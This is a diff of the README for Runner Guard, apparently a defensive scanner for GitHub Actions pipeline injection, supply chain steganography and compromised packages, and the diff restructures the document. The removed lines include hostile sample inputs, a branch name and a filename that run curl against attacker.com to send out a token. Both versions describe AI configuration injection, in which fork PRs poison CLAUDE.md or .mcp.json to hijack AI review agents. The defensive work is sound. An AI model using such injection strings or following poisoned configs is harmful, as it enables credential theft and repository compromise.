@@ -1,217 +1,193 @@
 # Runner Guard
 
-**CI/CD source-to-sink vulnerability scanner for GitHub Actions**
+[![License: AGPL-3.0](https://img.shields.io/badge/License-AGPL--3.0-blue.svg)](LICENSE)
+[![Release](https://img.shields.io/github/v/release/Vigilant-LLC/runner-guard)](https://github.com/Vigilant-LLC/runner-guard/releases)
+[![Go](https://img.shields.io/badge/Go-1.26+-00ADD8?logo=go)](https://go.dev)
 
-On March 1, 2026, an autonomous AI agent compromised multiple high-profile open-source projects in under 20 minutes using misconfigured CI/CD pipelines. The agent forked repos, submitted pull requests, and exfiltrated Personal Access Tokens through `pull_request_target` workflows that checked out fork code in privileged contexts. Runner Guard catches the exact vulnerability class that made it possible.
+**CI/CD supply chain security scanner for GitHub Actions**
 
-Runner Guard performs source-to-sink vulnerability scanning (also known as static taint analysis) on GitHub Actions workflow files to detect injection paths -- from attacker-controlled inputs (fork code, branch names, issue comments, PR titles) to dangerous sinks (shell execution, secret access, network exfiltration). It detects AI configuration injection attacks across Claude (CLAUDE.md), GitHub Copilot (copilot-instructions.md), Cursor (.cursorrules), and MCP tooling (.mcp.json), and scans for supply chain steganography including the GlassWorm campaign's invisible Unicode payload technique and known IOCs.
+Runner Guard detects pipeline injection vulnerabilities, unpinned supply chain dependencies, AI configuration poisoning, and invisible steganographic payloads in GitHub Actions workflows. It checks your installed packages against known compromised versions, scans multiple repos in parallel, and auto-fixes what it finds.
 
----
-
-## The Attacks Explained
-
-### CI/CD Pipeline Injection
-
-GitHub Actions workflows triggered by `pull_request_target` run in the context of the base (target) repository, not the fork. This means they have access to repository secrets, write-scoped GITHUB_TOKEN, and all configured permissions. The trigger exists so maintainers can run trusted operations (labeling, commenting) on incoming PRs. The critical mistake is combining this privileged trigger with `actions/checkout` pointing at the pull request's head -- the fork code. When a workflow does this, every file in the attacker's fork executes with the base repository's full credentials.
-
-The attack chain is straightforward: an attacker forks the target repository, modifies build scripts, test configurations, Makefiles, or package manager hooks to include malicious commands (secret exfiltration, backdoor injection, release tampering), then opens a pull request. The `pull_request_target` workflow checks out the fork code and runs the build. The malicious commands execute with write access to the repository and all its secrets. In documented incidents, attackers exfiltrated Personal Access Tokens to external servers, then used them to push malicious commits directly to main branches -- all within minutes, fully automated by AI agents. The same pattern applies to `issue_comment` triggers where branch names or comment bodies are interpolated into shell commands without sanitization.
-
-### Supply Chain Steganography
-
-In March 2026, the GlassWorm campaign compromised 433+ components across GitHub, npm, and VS Code/OpenVSX using a technique that is invisible to code review: Unicode steganography. Attackers injected invisible characters -- variation selectors, zero-width spaces, tag characters -- into source files. These characters are completely hidden in code editors, terminals, and GitHub's diff viewer, but encode executable payloads that activate during CI/CD pipeline runs.
-
-The decoded ZOMBI module performed credential harvesting, cryptocurrency wallet theft, SOCKS proxy deployment, and used the Solana blockchain for command-and-control. The attack targeted files that CI pipelines trust implicitly: `setup.py`, `package.json`, build scripts, and workflow YAML itself. Because the malicious payload is invisible, standard code review and even `git diff` cannot detect it -- only byte-level scanning reveals the hidden characters.
-
-Runner Guard detects this attack class at the byte level: invisible Unicode in workflow files (RGS-016), in referenced scripts executed by workflows (RGS-017), and known IOC patterns and eval+decode payload techniques in run blocks (RGS-018). Threat signatures are loaded from an updatable `signatures.yaml` embedded in the binary, so new indicators can be added without code changes.
-
----
-
-## How It Works
-
-Runner Guard uses a four-stage analysis pipeline:
-
-1. **Parser** -- Reads GitHub Actions workflow YAML files and builds a structured representation of triggers, permissions, jobs, steps, expressions, and action references. Handles matrix strategies, reusable workflows, composite actions, and tolerates real-world YAML edge cases (under-indented block scalars, embedded control characters, mixed line endings) that strict parsers reject.
-
-2. **Source-to-Sink Tracker** -- Identifies attacker-controlled sources (`github.event.pull_request.head.sha`, `github.head_ref`, `github.event.comment.body`, `github.event.pull_request.title`, fork-checked-out file paths) and traces them through expression interpolations, environment variables, step outputs, and file artifacts to dangerous sinks (shell `run:` blocks, action `with:` inputs, network calls).
-
-3. **Rule Engine** -- Evaluates 18 detection rules (RGS-001 through RGS-019) against the parsed workflow and source-to-sink graph. Each rule defines source patterns, sink patterns, required context conditions (trigger type, permissions, checkout target), and severity. Rules are defined in YAML for easy extension. Threat signatures (IOC patterns) are loaded from an updatable `signatures.yaml` file embedded in the binary.
-
-4. **Reporter** -- Outputs findings in multiple formats: human-readable console output with color and context, JSON for programmatic consumption, and SARIF for integration with GitHub Code Scanning, VS Code, and other SARIF-compatible tools.
-
----
-
-## Features
-
-- **18 detection rules** covering fork checkout exploits, expression injection, secret exfiltration, unpinned actions, AI config injection, and supply chain steganography
-- **GlassWorm supply chain attack detection** -- Unicode steganography scanning, known IOC matching, and eval+decode payload pattern detection with updatable threat signatures
-- **AI config injection detection** across Claude, GitHub Copilot, Cursor, and MCP tooling -- the first scanner to cover this attack surface
-- **Source-to-sink vulnerability scanning** tracing attacker-controlled inputs through expressions, environment variables, and step outputs to dangerous sinks
-- **SARIF output** for native GitHub Code Scanning integration -- findings appear in the Security tab
-- **GitHub Action** -- drop-in workflow to scan every pull request in 10 lines of YAML
-- **Remote scanning** -- scan any public GitHub repo by URL without cloning
-- **Baseline management** -- suppress known findings and surface only new vulnerabilities
-- **Auto-fix** -- pin unpinned third-party actions to immutable commit SHAs, extract unsafe expressions from `run:` blocks into `env:` mappings with shell-aware syntax (bash, PowerShell, cmd)
-- **Inline suppression** -- silence individual findings with `# runner-guard:ignore` comments
-- **Single binary** -- zero dependencies, all rules embedded, runs anywhere Go compiles
-
----
-
-## Demo Scenarios
-
-Runner Guard ships with built-in demo scenarios that demonstrate each attack class against realistic vulnerable workflows.
-
-### Fork Checkout Kill Chain
-
-![Fork Checkout Demo](docs/demo-fork-checkout.gif)
-
-The most common CI/CD pipeline attack: a `pull_request_target` workflow checks out fork code in the privileged base repository context, giving an attacker's build scripts full access to repository secrets. Detects the checkout itself (RGS-001), secret exposure to fork code (RGS-007), unpinned actions vulnerable to tag hijacking (RGS-009), and network exfiltration of secrets (RGS-012).
-
-```bash
-runner-guard demo --scenario fork-checkout
 ```
-
-### Expression Injection (Microsoft/Akri Pattern)
-
-![Expression Injection Demo](docs/demo-microsoft.gif)
-
-Modeled after the real-world vulnerability in Microsoft's Akri project. An `issue_comment` trigger interpolates attacker-controlled data -- branch names, comment bodies -- directly into shell `run:` blocks without sanitization. An attacker sets a branch name like `x"; curl attacker.com/steal?t=$TOKEN #` and the shell executes it. Detects branch name injection (RGS-002), missing authorization checks (RGS-004), curl-pipe-bash patterns (RGS-006), and secrets in CLI arguments (RGS-008).
-
-```bash
-runner-guard demo --scenario microsoft
-```
-
-### AI Configuration Injection
-
-![AI Config Injection Demo](docs/demo-ai-injection.gif)
-
-A novel attack surface unique to Runner Guard's detection capabilities. When a `pull_request_target` workflow checks out fork code, an attacker can modify AI agent configuration files -- CLAUDE.md, copilot-instructions.md, .cursorrules, .mcp.json -- to inject malicious instructions into AI code review agents running in privileged CI contexts. Detects AI config injection (RGS-010) and MCP config hijacking (RGS-011).
-
-```bash
-runner-guard demo --scenario ai-injection
-```
-
-### GlassWorm Supply Chain Attack
-
-![GlassWorm Detection Demo](docs/glassworm-demo.gif)
-
-Demonstrates detection of the GlassWorm campaign's invisible Unicode steganography technique. The demo workflow contains embedded invisible characters, known malware IOC variables, and dangerous eval+decode patterns -- all techniques used to compromise 433+ components across GitHub, npm, and VS Code/OpenVSX. Detects invisible Unicode in workflow files (RGS-016), known GlassWorm IOCs, and suspicious eval+decode payload patterns (RGS-018).
-
-```bash
-runner-guard demo --scenario glassworm
+             ┌───────────────────────────┐
+             │  Workflow YAML / Repos    │
+             │  Lock files / Remote URL  │
+             └─────────────┬─────────────┘
+                           │
+     ┌─────────────┬───────┼───────┬─────────────┐
+     ▼             ▼       ▼       ▼             ▼
+┌──────────┐ ┌──────────┐ ┌──────────┐ ┌──────────┐
+│ Workflow │ │ check    │ │ audit    │ │ Batch    │
+│ Scan     │ │ -deps    │ │ -deps    │ │ Scan     │
+│          │ │          │ │          │ │          │
+│ Taint    │ │ Lock     │ │ Resolve  │ │ Multi-   │
+│ Perms    │ │ files    │ │ deps to  │ │ repo     │
+│ IOCs     │ │ Known    │ │ repos    │ │ Parallel │
+│          │ │ bad vers │ │ Scan CI  │ │ Scoring  │
+└────┬─────┘ └────┬─────┘ └────┬─────┘ └────┬─────┘
+     │            │            │            │
+     └────────────┴─────┬──────┴────────────┘
+                        ▼
+             ┌───────────────────────────┐
+             │  Runner Guard Score       │
+             │  0-100 / Letter grade     │
+             │  Pinning / Permissions /  │
+             │  Injection / Triggers /   │
+             │  IOCs                     │
+             └─────────────┬─────────────┘
+                           │
+     ┌─────────────┬───────┼───────┬─────────────┐
+     ▼             ▼       ▼       ▼             ▼
+┌──────────┐ ┌──────────┐ ┌──────────┐ ┌──────────┐
+│  Report  │ │ Auto-Fix │ │ CI Gate  │ │ Alerts   │
+│          │ │          │ │          │ │(optional)│
+│ Console  │ │ Pin to   │ │ Pass /   │ │ Slack    │
+│ JSON     │ │ SHAs     │ │ Fail     │ │ PagerDuty│
+│ SARIF    │ │ Extract  │ │ SARIF    │ │ Webhook  │
+│ CSV      │ │ envs     │ │ upload   │ │          │
+└──────────┘ └──────────┘ └──────────┘ └──────────┘
 ```
 
 ---
 
 ## Install
 
-**One-liner (macOS/Linux):**
-
 ```bash
-curl -sSfL https://raw.githubusercontent.com/Vigilant-LLC/runner-guard/main/install.sh | bash
-```
-
-**Homebrew (macOS/Linux):**
-
-```bash
+# Homebrew (macOS/Linux)
 brew install Vigilant-LLC/tap/runner-guard
+
+# Docker
+docker pull ghcr.io/vigilant-llc/runner-guard:latest
+
+# One-liner (macOS/Linux)
+curl -sSfL https://raw.githubusercontent.com/Vigilant-LLC/runner-guard/main/install.sh | bash
+
+# From source
+go install github.com/Vigilant-LLC/runner-guard/v3/cmd/runner-guard@latest
 ```
 
-**From source:**
-
-```bash
-go install github.com/Vigilant-LLC/runner-guard/cmd/runner-guard@latest
-```
-
-**Download binaries:**
-
-Pre-built binaries for Linux, macOS, and Windows (amd64/arm64) are available on the [Releases page](https://github.com/Vigilant-LLC/runner-guard/releases).
+Pre-built binaries for Linux, macOS, and Windows (amd64/arm64) on the [Releases page](https://github.com/Vigilant-LLC/runner-guard/releases).
 
 ---
 
-## Usage
+## Features
+
+- **18 detection rules** covering fork checkout exploits, expression injection, secret exfiltration, unpinned actions, AI config injection, and supply chain steganography with permissions-aware severity
+- **41 compromised package versions** across 13 confirmed supply chain attack campaigns (UNC1069/Axios, TeamPCP, CanisterWorm/CanisterSprawl, npm debug/chalk, Solana web3.js, and more)
+- **65 threat signatures across 8 campaign files** -- GlassWorm, TeamPCP (including Phase 5 CanisterWorm), UNC1069/Axios, Telnyx, prt-scan, Strapi-Cryptosteal, and general supply chain IOCs. Grounded in [Vigilant's 50K-repository CI/CD security research](https://www.vigilantdefense.com/research/github-top-50k-repos-cicd-security-scan).
+- **Upstream pipeline audit** -- `audit-deps` resolves your dependencies to source repos and scans each repo's CI/CD pipeline, answering "are my dependencies' build pipelines secure?"
+- **Continuous monitoring** -- `monitor` polls npm and PyPI registries for new releases of your dependencies, alerts on compromised versions and IOC signature matches via console, Slack, PagerDuty, or generic webhook
+- **Org-wide scanning** -- `scan --org myorg` enumerates all public repos in a GitHub organization and scans them in parallel
+- **Batch scanning** -- scan multiple repos from a file or stdin with `--repos`, parallel scanning with `--concurrency`, output as console summary table, JSON, or CSV
+- **Runner Guard Score** -- CI/CD security score (0-100) with letter grade and category breakdown (Pinning, Permissions, Injection, Triggers, IOCs)
+- **AI config injection detection** across Claude, GitHub Copilot, Cursor, and MCP tooling -- the first scanner to cover this attack surface
+- **Auto-fix** -- pin unpinned third-party actions to immutable commit SHAs, extract unsafe expressions from `run:` blocks into `env:` mappings
+- **Interactive CLI menu** -- run `runner-guard` with no arguments for a guided experience
+- **SARIF output** for native GitHub Code Scanning integration
+- **Remote scanning** -- scan any public GitHub repo by URL without cloning
+- **Docker image** -- 10MB distroless container on `ghcr.io/vigilant-llc/runner-guard`
+- **Single binary** -- zero dependencies, all rules embedded, runs anywhere Go compiles
+
+---
+
+## Quick Start
+
+### Scan a repo
 
 ![Runner Guard Scan](docs/scan-clean.gif)
 
-### Scan workflows
-
-**Important:** When given a directory, Runner Guard first looks for `.github/workflows/` and scans all YAML files there. If that directory doesn't exist, it **recursively scans all `.yml`/`.yaml` files** under the given path. Always point it at a specific repository root or workflows directory -- never at `/`, `~`, or other broad system paths.
-
 ```bash
-# Scan all workflows in current repo (looks for .github/workflows/)
-runner-guard scan .
-
-# Scan a specific workflows directory
-runner-guard scan path/to/.github/workflows/
-
-# Scan a single file
-runner-guard scan .github/workflows/ci.yml
-
-# Run only steganography/supply-chain rules
-runner-guard scan . --group steganography
-
-# Run only specific rules
-runner-guard scan . --rules RGS-016,RGS-018
-
-# Combine groups and rules (union)
-runner-guard scan . --group ai-config --rules RGS-001
-
-# Output as SARIF for GitHub Code Scanning
-runner-guard scan . --format sarif --output results.sarif
-
-# Output as JSON
-runner-guard scan . --format json
-
-# Fail on high severity or above (for CI gates)
-runner-guard scan . --fail-on high
+runner-guard scan .                              # local repo
+runner-guard scan github.com/owner/repo          # remote repo
+runner-guard scan . --format sarif --output r.sarif  # SARIF for GitHub Security tab
+runner-guard scan . --fail-on high               # CI gate
 ```
 
-**Rule groups:** `injection`, `permissions`, `secrets`, `supply-chain`, `ai-config`, `steganography`, `debug`
+### Audit upstream dependency pipelines
 
-### Auto-fix workflows
+![Audit Dependencies](docs/audit-deps-demo.gif)
 
 ```bash
-# Pin all unpinned third-party actions and extract unsafe expressions to env mappings
-runner-guard fix .
-
-# Dry run -- show what would be fixed without modifying files
-runner-guard fix . --dry-run
+runner-guard audit-deps .                        # scan upstream CI/CD pipelines
+runner-guard audit-deps . --format json          # JSON output
+runner-guard audit-deps . --concurrency 10       # parallel scanning
 ```
 
-The fix engine:
-- **Pins actions** to immutable commit SHAs with version comments for readability
-- **Extracts Tier-1 expressions** (`github.head_ref`, `github.event.pull_request.title`, `github.event.inputs.*`, etc.) from `run:` blocks into `env:` mappings
-- **Extracts secrets** (`secrets.*`, `github.token`) from `run:` blocks into `env:` mappings
-- **Shell-aware syntax** -- uses `${VAR}` for bash, `$env:VAR` for PowerShell, `%VAR%` for cmd
-- **Handles single-quoted contexts** -- GitHub Actions expands `${{ }}` before the shell runs, so single quotes don't protect against injection. The engine uses bash string concatenation to safely extract from single-quoted strings.
-- **Skips brace expansions** -- `{1..${{ expr }}}` patterns are left alone since brace expansion happens before variable expansion in bash
+### Check for compromised packages
 
-### Run demo scenarios
+![Check Dependencies](docs/check-deps-demo.gif)
 
 ```bash
-# Run all demo scenarios with annotated output
-runner-guard demo
-
-# Run a specific scenario
-runner-guard demo --scenario fork-checkout
-runner-guard demo --scenario microsoft
-runner-guard demo --scenario ai-injection
-runner-guard demo --scenario glassworm
-
-# List available scenarios
-runner-guard demo --list
+runner-guard check-deps .                        # scan lock files
+runner-guard check-deps . --format json          # JSON output
 ```
 
-### Baseline management
+### Batch scan multiple repos
+
+![Batch Scan](docs/batch-demo.gif)
 
 ```bash
-# Generate a baseline from current findings (suppress known issues)
-runner-guard baseline create
+runner-guard scan --repos repos.txt              # from file
+runner-guard scan --repos repos.txt --concurrency 10 --format csv
+cat repos.txt | runner-guard scan --repos -      # from stdin
+```
 
-# Scan showing only new findings not in baseline
-runner-guard scan . --baseline .runner-guard-baseline.json
+### Monitor dependencies
 
-# Update baseline after triaging new findings
-runner-guard baseline update
+![Monitor Dependencies](docs/monitor-demo.gif)
+
+```bash
+runner-guard monitor .                           # watch for new compromised releases
+runner-guard monitor . --interval 60             # poll every 60 seconds
+runner-guard monitor . --alert slack --webhook-url https://hooks.slack.com/...
+runner-guard monitor . --alert pagerduty         # uses RUNNER_GUARD_PAGERDUTY_KEY env var
+runner-guard monitor . --alert webhook           # POST JSON to RUNNER_GUARD_WEBHOOK_URL
+```
+
+**Environment variables for alerting:**
+
+| Variable | Description |
+|----------|-------------|
+| `RUNNER_GUARD_WEBHOOK_URL` | Webhook URL for Slack or generic webhook alerts |
+| `RUNNER_GUARD_PAGERDUTY_KEY` | PagerDuty Events API v2 routing key |
+| `GITHUB_TOKEN` | GitHub API token for higher rate limits (5,000 req/hr vs 60) |
+
+### Scan an entire organization
+
+![Org Scan](docs/org-scan-demo.gif)
+
+```bash
+runner-guard scan --org myorg                    # all public repos in org
+runner-guard scan --org myorg --concurrency 10 --format csv
+```
+
+### Auto-fix
+
+```bash
+runner-guard fix .                               # pin actions + extract expressions
+runner-guard fix . --dry-run                     # preview changes
+```
+
+### Docker
+
+```bash
+# Scan a local repo
+docker run -v $(pwd):/app ghcr.io/vigilant-llc/runner-guard scan /app
+
+# Remote scan
+docker run ghcr.io/vigilant-llc/runner-guard scan github.com/owner/repo
+
+# Monitor with PagerDuty alerts
+docker run -e RUNNER_GUARD_PAGERDUTY_KEY=R012345... \
+  -v $(pwd):/app ghcr.io/vigilant-llc/runner-guard monitor /app
+```
+
+### Interactive menu
+
+![Interactive Menu](docs/menu-demo.gif)
+
+```bash
+runner-guard                                     # no args = guided menu
 ```
 
 ---
@@ -221,35 +197,29 @@ runner-guard baseline update
 | ID | Name | Severity | Description |
 |----|------|----------|-------------|
 | RGS-001 | pull_request_target with Fork Code Checkout | Critical | Workflow checks out fork code in privileged base repo context with secret access |
-| RGS-002 | Expression Injection via Untrusted Input | Critical | Attacker-controlled input (branch name, PR title, comment body) interpolated directly in shell `run:` block |
-| RGS-003 | Dynamic Command Construction from Step Outputs | High | Step outputs combined with git diff/find/ls commands to construct shell commands dynamically |
-| RGS-004 | Privileged Trigger with Secrets and No Author Check | High | `issue_comment` or similar trigger with secrets access and no `author_association` or membership verification |
-| RGS-005 | Excessive Permissions on Untrusted Trigger | Medium | Write permissions granted on workflows triggered by external users |
-| RGS-006 | Dangerous Sink in Run Block | High | Remote script fetched and piped directly to shell interpreter (curl pipe bash) |
-| RGS-007 | Unpinned Third-Party Action | Medium | Action referenced by mutable tag instead of immutable commit SHA |
-| RGS-008 | Secrets Exposure in Run Block | Medium | Secret or token interpolated directly in `run:` block instead of passed via `env:` mapping |
-| RGS-009 | Fork Code Execution via Build Tools | Critical | Build tools (make, npm, pip, cargo) execute attacker-controlled code from fork checkout |
-| RGS-010 | AI Agent Config Poisoning via Fork PR | High | CLAUDE.md or similar AI config loaded from fork-controlled checkout |
-| RGS-011 | MCP Config Injection via Fork Checkout | High | .mcp.json or MCP config file read from fork-controlled checkout |
-| RGS-012 | External Network Access with Secrets Context | Medium | Outbound HTTP request with secret data in privileged workflow context |
-| RGS-014 | Expression Injection via workflow_dispatch Input | High | `workflow_dispatch` input interpolated directly in shell `run:` block |
-| RGS-015 | Actions Runner Debug Logging Enabled | Medium | `ACTIONS_RUNNER_DEBUG` or `ACTIONS_STEP_DEBUG` enabled, exposing secrets in logs |
-| RGS-016 | Unicode Steganography in Workflow File | Critical | Invisible Unicode characters detected in workflow YAML -- active compromise indicator |
-| RGS-017 | Unicode Steganography in Referenced Script | High | Invisible Unicode in files executed by the workflow (setup.py, package.json, etc.) |
-| RGS-018 | Suspicious Payload Execution Pattern | High | Eval+decode chains, known malware IOCs, or C2 patterns in workflow `run:` blocks |
-| RGS-019 | Step Output Interpolated in run Block | Medium | `steps.*.outputs.*` expression interpolated directly in `run:` block -- may carry attacker-controlled data via PR filenames or user input |
+| RGS-002 | Expression Injection via Untrusted Input | Critical | Attacker-controlled input interpolated directly in shell `run:` block |
+| RGS-003 | Dynamic Command Construction from Step Outputs | High | Step outputs combined with git diff/find/ls to construct shell commands |
+| RGS-004 | Privileged Trigger with No Author Check | High | `issue_comment` trigger with secrets and no authorization check |
+| RGS-005 | Excessive Permissions on Untrusted Trigger | Medium | Write permissions on workflows triggered by external users |
+| RGS-006 | Dangerous Sink in Run Block | High | Remote script piped to shell (curl pipe bash) |
+| RGS-007 | Unpinned Third-Party Action | Medium/Low | Mutable tag instead of commit SHA. Low when job has read-only permissions. |
+| RGS-008 | Secrets Exposure in Run Block | Medium | Secret interpolated in `run:` block instead of `env:` mapping |
+| RGS-009 | Fork Code Execution via Build Tools | Critical | Build tools execute attacker code from fork checkout |
+| RGS-010 | AI Agent Config Poisoning via Fork PR | High | CLAUDE.md or AI config loaded from fork checkout |
+| RGS-011 | MCP Config Injection via Fork Checkout | High | .mcp.json read from fork-controlled checkout |
+| RGS-012 | External Network Access with Secrets | Medium | Outbound HTTP with secrets in privileged context |
+| RGS-014 | Expression Injection via workflow_dispatch | High | Dispatch input interpolated in shell `run:` block |
+| RGS-015 | Actions Runner Debug Logging Enabled | Medium | Debug env vars exposing secrets in logs |
+| RGS-016 | Unicode Steganography in Workflow File | Critical | Invisible Unicode in YAML -- active compromise indicator |
+| RGS-017 | Unicode Steganography in Referenced Script | High | Invisible Unicode in files executed by workflows |
+| RGS-018 | Suspicious Payload Execution Pattern | High | Eval+decode chains, known IOCs, C2 patterns |
+| RGS-019 | Step Output Interpolated in run Block | Medium | Step output may carry attacker-controlled data |
 
-**RGS-010** and **RGS-011** are unique to Runner Guard. No other CI/CD security scanner detects AI configuration injection attacks where an attacker modifies CLAUDE.md, .claude/settings.json, .mcp.json, or mcp-config.json in a fork pull request to hijack AI code review agents running in privileged CI contexts.
-
-**RGS-019** detects step outputs (`${{ steps.*.outputs.* }}`) interpolated directly in `run:` blocks. Step outputs may carry attacker-controlled data -- for example, a step that runs `git diff --name-only` on a pull request produces filenames that an attacker controls. When those filenames flow through `$GITHUB_OUTPUT` into a step output and are interpolated directly into a shell script, an attacker can craft filenames like `$(curl attacker.com)` to achieve command injection. This rule flags all step output interpolations for manual review, as not all step outputs are dangerous -- the risk depends on what the producing step does.
-
-**RGS-016**, **RGS-017**, and **RGS-018** detect the GlassWorm supply chain attack and related steganographic techniques. RGS-016 performs byte-level scanning of workflow files for invisible Unicode characters (variation selectors, zero-width chars, tag characters) used to encode hidden payloads. RGS-017 extends this analysis to files referenced and executed by workflows (setup.py, package.json, Dockerfiles, shell scripts). RGS-018 matches known IOC patterns from the GlassWorm campaign and detects dangerous eval+decode execution patterns. Threat signatures are loaded from an embedded `signatures.yaml` that can be updated without code changes.
+**RGS-010** and **RGS-011** are unique to Runner Guard. No other CI/CD scanner detects AI configuration injection attacks.
 
 ---
 
 ## GitHub Action
-
-Add Runner Guard to your repository as a GitHub Action to automatically scan workflow changes on every pull request:
 
 ```yaml
 name: Runner Guard Security Scan
@@ -268,57 +238,152 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - uses: Vigilant-LLC/runner-guard@v1
+      - uses: Vigilant-LLC/runner-guard@025efb26fa44000131d96b036ed1e17b2ff0a049 # v3.1.5
         with:
           fail-on: high
           sarif-upload: 'true'
 ```
 
-Findings appear directly in the GitHub Security tab under Code Scanning alerts.
+Findings appear in the GitHub Security tab under Code Scanning alerts.
 
-To make the scan a required check that blocks PRs with vulnerabilities, enable branch protection: **Settings → Branches → Add rule → Require status checks** and select the `runner-guard` job.
+---
+
+## Demo Scenarios
+
+### Fork Checkout Kill Chain
+
+![Fork Checkout Demo](docs/demo-fork-checkout.gif)
+
+`pull_request_target` checks out fork code with full secret access. Detects RGS-001 (checkout), RGS-007 (unpinned actions), RGS-009 (build tool execution), RGS-012 (exfiltration).
+
+```bash
+runner-guard demo --scenario fork-checkout
+```
+
+### Expression Injection (Microsoft/Akri Pattern)
+
+![Expression Injection Demo](docs/demo-microsoft.gif)
+
+`issue_comment` trigger interpolates attacker data into shell. Detects RGS-002 (injection), RGS-004 (no auth check), RGS-006 (curl pipe bash), RGS-008 (secrets in args).
+
+```bash
+runner-guard demo --scenario microsoft
+```
+
+### AI Configuration Injection
+
+![AI Config Injection Demo](docs/demo-ai-injection.gif)
+
+Fork PR modifies CLAUDE.md/copilot-instructions.md to hijack AI agents in privileged CI. Detects RGS-010 (AI config) and RGS-011 (MCP config).
+
+```bash
+runner-guard demo --scenario ai-injection
+```
+
+### GlassWorm Supply Chain Attack
+
+![GlassWorm Detection Demo](docs/glassworm-demo.gif)
+
+Invisible Unicode steganography, known IOC variables, eval+decode patterns. Detects RGS-016 (Unicode), RGS-018 (IOC patterns).
+
+```bash
+runner-guard demo --scenario glassworm
+```
+
+---
+
+## Advanced Usage
+
+### Rule groups and filters
+
+```bash
+runner-guard scan . --group steganography           # scan only steganography rules
+runner-guard scan . --rules RGS-016,RGS-018         # specific rules
+runner-guard scan . --group ai-config --rules RGS-001  # combine
+```
+
+**Groups:** `injection`, `permissions`, `secrets`, `supply-chain`, `ai-config`, `steganography`, `debug`
+
+### Auto-fix details
+
+The fix engine:
+- **Pins actions** to immutable commit SHAs with version comments
+- **Extracts Tier-1 expressions** from `run:` blocks into `env:` mappings
+- **Extracts secrets** from `run:` blocks into `env:` mappings
+- **Shell-aware** -- `${VAR}` for bash, `$env:VAR` for PowerShell, `%VAR%` for cmd
+- **Handles single-quoted contexts** and **skips brace expansions**
+
+### Baseline management
+
+```bash
+runner-guard baseline create                         # generate baseline
+runner-guard scan . --baseline .runner-guard-baseline.json  # suppress known
+runner-guard baseline update                         # update after triage
+```
+
+### Inline suppression
+
+```yaml
+- uses: some-org/action@v1  # runner-guard:ignore
+```
+
+---
+
+## The Threat Landscape
+
+### Active Supply Chain Campaign (March -- April 2026)
+
+A coordinated open source software supply chain attack campaign has escalated through multiple phases against npm, PyPI, and GitHub Actions:
+
+- **Phase 1-2 (March 12)**: reviewdog and tj-actions/changed-files compromised, harvesting CI/CD credentials from 23,000+ repositories
+- **Phase 3 (March 19-27)**: Trivy, Checkmarx, LiteLLM, and Telnyx compromised by TeamPCP. Cisco lost 300+ source code repos.
+- **Phase 4 (March 30)**: Axios (100M weekly downloads) compromised with a cross-platform RAT. Attributed to North Korean threat actor UNC1069.
+- **Phase 5 (April 21-22)**: TeamPCP-tracked **CanisterWorm** / **CanisterSprawl** self-propagating npm worm hit pgserve, @automagik/genie (Namastex Labs), @fairwords/*, and @openwebconcept/* packages. Uses Internet Computer Protocol (ICP) canister dead-drop infrastructure with RSA-encrypted exfiltration and propagates across both npm and PyPI.
+- **Concurrent (April 21-22)**: **Strapi-Cryptosteal** uploaded 36 malicious npm packages masquerading as Strapi CMS plugins from four sock-puppet accounts, targeting cryptocurrency platforms with Redis RCE and PostgreSQL credential scanning.
+
+Runner Guard includes IOC signatures for all confirmed phases organized in `rules/signatures/` by campaign. For deeper analysis of how these attacks intersect with the broader open source ecosystem, see [Vigilant's research on CI/CD security across the top 50,000 GitHub repositories](https://www.vigilantdefense.com/research/github-top-50k-repos-cicd-security-scan).
+
+### CI/CD Pipeline Injection
+
+Workflows triggered by `pull_request_target` run with the base repository's secrets. When combined with `actions/checkout` pointing at fork code, an attacker's build scripts execute with full credentials. In documented incidents, attackers exfiltrated PATs and pushed malicious commits to main branches within minutes, fully automated by AI agents.
+
+### Supply Chain Steganography
+
+The GlassWorm campaign compromised 433+ components using invisible Unicode characters that encode executable payloads invisible to code review. Runner Guard detects this at the byte level (RGS-016/017/018).
+
+### AI Config Injection
+
+When `pull_request_target` workflows check out fork code, attackers can modify CLAUDE.md, copilot-instructions.md, .cursorrules, or .mcp.json to hijack AI code review agents. Runner Guard is the first scanner to detect this attack surface (RGS-010/011).
 
 ---
 
 ## Contributing
 
-Runner Guard welcomes contributions, especially new detection rules. To add a rule:
+Runner Guard welcomes contributions, especially new detection rules:
 
-1. Create a YAML rule file in `rules/` following the existing format (see `rules/RGS-001-prt-fork-checkout.yaml` for reference).
-2. Add detection logic in `internal/rules/` if the rule requires new source or sink patterns.
-3. Add a test case in `internal/taint/` with a sample vulnerable workflow. (The `taint` package name is an industry-standard term used internally.)
-4. Add a demo workflow in `demo/vulnerable/workflows/` if the rule covers a distinct attack scenario.
-5. Submit a pull request with a description of the real-world attack pattern the rule detects.
+1. Create a YAML rule file in `rules/` (see `rules/RGS-001-prt-fork-checkout.yaml`)
+2. Add detection logic in `internal/rules/` if needed
+3. Add a test case in `internal/taint/`
+4. Submit a PR describing the real-world attack pattern
 
-To add threat signatures (IOC patterns for RGS-018) without writing Go code, edit `rules/signatures.yaml` and rebuild. Each signature needs an ID, regex pattern, threat actor name, and severity.
+To add threat signatures without writing Go code, add a YAML file to `rules/signatures/` and rebuild. See existing files for format.
 
-Please also report false positives. Accuracy is critical for a security tool -- a scanner that cries wolf gets disabled.
+Report false positives. Accuracy is critical -- a scanner that cries wolf gets disabled.
 
 ---
 
 ## About Vigilant
 
-[Vigilant](https://vigilantnow.com) is a cybersecurity company with 16 years of experience standing between organizations and the threats that want to destroy them. We don't believe in passive defense -- we operate with a warfare mindset, hunting threats before they become breaches.
+[Vigilant](https://vigilantdefense.com) is a cybersecurity company who stands between organizations and the threats that want to destroy them. We don't believe in passive defense -- we operate with a warfare mindset, hunting threats before they become breaches.
 
-We built Runner Guard because we've weaponized these exact attack chains against banks, government agencies, and critical infrastructure in red team engagements. We know what these vulnerabilities look like from both sides of the wire. When autonomous AI agents started exploiting them at scale, we built the scanner we wished existed.
+We built Runner Guard because we've weaponized these exact attack chains against banks, government agencies, and critical infrastructure in red team engagements. When autonomous AI agents started exploiting them at scale, we built the scanner we wished existed.
 
-Our approach is built on three pillars:
-
-- **Forensically Validated Detection & Response (FVDR)** -- our proprietary methodology that treats every detection as evidence, not just an alert. We don't just find threats. We prove them, document them, and guarantee they're closed.
-
-- **[ThreatCert](https://vigilantnow.com)**, our attack surface intelligence platform. Where Runner Guard detects known pipeline injection patterns, ThreatCert maps your full external attack surface, models complete kill chains, and produces audit-ready evidence packages that satisfy regulators and boards, not just security teams.
-
